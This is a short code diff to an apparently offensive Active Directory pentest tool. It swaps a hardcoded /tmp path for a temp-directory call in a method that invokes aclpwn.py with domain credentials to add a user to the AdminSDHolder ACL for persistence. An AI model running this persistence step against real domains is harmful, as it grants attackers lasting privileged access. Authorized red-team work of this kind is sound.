@@ -10,6 +10,7 @@ For authorized security testing only.
 Copyright (c) 2024-2025 BlackSentinel Strike - All Rights Reserved
 """
 import subprocess
+import tempfile
 from modules import safe_exec
 import json
 import os
@@ -908,10 +909,11 @@ class ADAttack:
         """Add user to AdminSDHolder for protected persistence"""
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Adding {target_user} to AdminSDHolder ACL")
+        restore_file = os.path.join(tempfile.gettempdir(), "aclpwn.restore")
         output = safe_exec.run_or(
             ["aclpwn.py", "-f", f"{username}", "-d", f"{domain}", "-p", f"{password}",
              "-r", "-t", f"{target_user}", "-d", f"{domain}",
-             "--restore", "/tmp/aclpwn.restore"],
+             "--restore", restore_file],
             fallback="[!] AdminSDHolder modification requires domain admin", timeout=60
         )
         self.results['adminsdholder'] = output
